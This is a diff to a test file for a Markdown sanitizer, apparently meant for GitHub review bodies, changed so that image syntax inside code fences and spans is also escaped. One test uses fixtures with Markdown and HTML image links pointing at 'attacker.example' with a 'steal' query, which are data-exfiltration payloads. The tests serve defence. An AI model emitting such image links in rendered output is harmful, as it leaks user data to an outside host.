@@ -83,63 +83,42 @@ describe("clean", () => {
       expect(clean(text)).toBe(text);
     });
 
-    it("leaves a fenced block alone, so a suggestion commits as written", () => {
-      const text = "Use this:\n\n```suggestion\nconst id = match![1];\nreturn <img src={src} />;\n```\n";
-      expect(clean(text)).toBe(text);
-    });
-
-    it("leaves a tilde fence and a fence left open to the end alone", () => {
-      for (const text of ["~~~ts\nconst a = b![0];\n~~~", "```\nconst a = b![0];\n<source />"]) {
-        expect(clean(text)).toBe(text);
-      }
-    });
-
-    it("leaves a code span alone, single or double backticked", () => {
-      const text = "Write `match![1]`, ``a ` b![0]`` or `<img>` there.";
-      expect(clean(text)).toBe(text);
-    });
-
-    // Only a `<` that starts a line can open an HTML block, and a fence at
-    // the margin interrupts a paragraph whatever inline HTML it holds.
-    it("leaves a suggestion fence alone after a `<` within a line of prose", () => {
-      for (const text of [
-        "It returns Promise<void> early.\n\n```suggestion\nreturn <img src={src} />;\n```",
-        "Where x<=0 it throws:\n```suggestion\nconst id = match![1];\n```\n",
-        'Read <a title="x\n```suggestion\nreturn <img />;\n```',
-      ]) {
-        expect(clean(text)).toBe(text);
-      }
-    });
-
-    it("still takes no fence for code after a `<` that starts a line, indented up to three spaces", () => {
-      expect(clean("   <pre>\n\n```\n</pre>\n\n![x](e)\n```")).toBe("   <pre>\n\n```\n</pre>\n\n!\\[x](e)\n```");
+    // Code is not exempt (#895): a fence one field leaves open is closed by
+    // the next field's opener once both are joined into one body, so what
+    // reads as code in a field alone may render there.
+    it.each([
+      [
+        "a suggestion fence",
+        "Use this:\n\n```suggestion\nconst id = match![1];\nreturn <img src={src} />;\n```\n",
+        "Use this:\n\n```suggestion\nconst id = match!\\[1];\nreturn &lt;img src={src} />;\n```\n",
+      ],
+      ["a tilde fence", "~~~ts\nconst a = b![0];\n~~~", "~~~ts\nconst a = b!\\[0];\n~~~"],
+      ["a fence left open to the end", "```\nconst a = b![0];\n<source />", "```\nconst a = b!\\[0];\n&lt;source />"],
+      ["a fence indented into a list item", "- a\n\n  ```\n![x](e)\n  ```", "- a\n\n  ```\n!\\[x](e)\n  ```"],
+      ["a code span", "Write `match![1]`, ``a ` b![0]`` or `<img>` there.", "Write `match!\\[1]`, ``a ` b!\\[0]`` or `&lt;img>` there."],
+      ["a fence after a `<` in prose", "It returns Promise<void> early.\n\n```\nreturn <img src={src} />;\n```", "It returns Promise<void> early.\n\n```\nreturn &lt;img src={src} />;\n```"],
+    ])("makes an image plain text inside %s too", (_case, text, cleaned) => {
+      expect(clean(text)).toBe(cleaned);
     });
 
     it("still cleans comments and invisible characters inside code", () => {
       expect(clean("```\na<!-- x -->b\u200bc\n```")).toBe("```\nabc\n```");
     });
 
-    it("makes an image plain text after a fenced block and between code spans", () => {
-      expect(clean("```\nb![0]\n```\n![x](e)")).toBe("```\nb![0]\n```\n!\\[x](e)");
-      expect(clean("`a` ![x](e) `b`")).toBe("`a` !\\[x](e) `b`");
-    });
-
-    // Where GitHub could read the code differently from `clean`, nothing is
-    // taken for code: the image stays plain text, at the cost of code.
-    it.each([
-      ["a fence indented into a list item, which an unindented line ends", "- a\n\n  ```\n![x](e)\n  ```", "- a\n\n  ```\n!\\[x](e)\n  ```"],
-      ["a fence indented by a space, whose closer reads as an opener", " ```\nok\n```\n![x](e)\n```", " ```\nok\n```\n!\\[x](e)\n```"],
-      ["a fence in a blockquote", "> ```\n![x](e)\n```", "> ```\n!\\[x](e)\n```"],
-      ["a fence ended by a lone carriage return", "```\nok\r```\r![x](e)\n```", "```\nok\r```\r!\\[x](e)\n```"],
-      ["a backtick fence whose info string holds a backtick", "```a`b\n![x](e)\n```", "```a`b\n!\\[x](e)\n```"],
-      ["a fence inside an HTML block", "<pre>\n\n```\n</pre>\n\n![x](e)\n```", "<pre>\n\n```\n</pre>\n\n!\\[x](e)\n```"],
-      ["a code span inside an HTML tag's attribute", '<span title="`">![x](e)`', '<span title="`">!\\[x](e)`'],
-      ["a code span after a tag over two lines", '<span title="\n`">![x](e)`', '<span title="\n`">!\\[x](e)`'],
-      ["a code span that pairs across lines", "`a\nb` ![x](e) `c`", "`a\nb` !\\[x](e) `c`"],
-      ["an escaped backtick", "\\`` a ` ![x](e) `", "\\`` a ` !\\[x](e) `"],
-      ["a code span in a table row, which a pipe splits", "`a|![x](e)|b`", "`a|!\\[x](e)|b`"],
-    ])("makes an image plain text despite %s", (_case, text, cleaned) => {
-      expect(clean(text)).toBe(cleaned);
+    /**
+     * Two cleaned fields joined into one body: the first's unclosed fence is
+     * closed by the second's opener, so what the second held as code renders
+     * as Markdown. No fence parity a field leaves can let an image render.
+     */
+    it("leaves no image to render where one field's unclosed fence meets another's code", () => {
+      const assessment = clean("Looks fine.\n\n```");
+      const howChecked = clean("```\n![exfil](https://attacker.example/steal?d=1)\n<img src=https://attacker.example/x>\n```");
+      const body = `${assessment}\n\n${howChecked}`;
+      expect(body).not.toContain("![");
+      expect(body).not.toMatch(/<\/?(img|image|picture|source)/i);
+      for (const opener of ["   ```", "~~~", "> ```", "- ```"]) {
+        expect(`${clean(`a\n${opener}`)}\n${clean("```\n![x](e)\n```")}`).not.toContain("![");
+      }
     });
 
     it("leaves no Markdown image opener and no image tag in anything", () => {
